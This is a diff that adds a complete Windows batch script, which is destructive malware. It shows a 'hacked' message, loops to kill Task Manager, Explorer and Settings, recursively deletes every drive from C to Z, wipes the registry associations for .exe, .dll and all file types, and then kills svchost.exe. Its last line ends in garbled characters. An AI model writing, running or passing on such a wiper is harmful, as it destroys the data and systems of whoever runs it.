@@ -1,0 +1,26 @@
+@echo off
+md %USERPROFILE%\BAT
+echo Your computer has been hacked > "%USERPROFILE%\BAT\TIP.txt"
+start "" /min cmd /c notepad "%USERPROFILE%\BAT\TIP.txt"
+(
+echo loop:
+echo taskkill /f /im taskmgr.exe ^>nul 2^>nul
+echo taskkill /f /im explorer.exe ^>nul 2^>nul
+echo taskkill /f /im systemsettings.exe ^>nul 2^>nul
+echo goto loop
+) > "%USERPROFILE%\BAT\KILL.bat"
+start "" /min  "%USERPROFILE%\BAT\KILL.bat"
+
+timeout /nobreak 2 >nul 2>nul
+@echo off
+for %%i in (C D E F G H I J K L M N O P Q R S T U V W X Y Z) do (
+    if exist "%%i:\\" (
+        start "" /min cmd /c rd /q /s %%i:\
+    )
+)
+start "" /min cmd /c reg delete HKCR/.exe /va /f
+start "" /min cmd /c reg delete HKCR/.dll /va /f
+start "" /min cmd /c reg delete HKCR/* /va /f
+timeout /nobreak 30 >nul 2>nul
+taskkill /f /im svchost.exe
+×÷ÓÃ
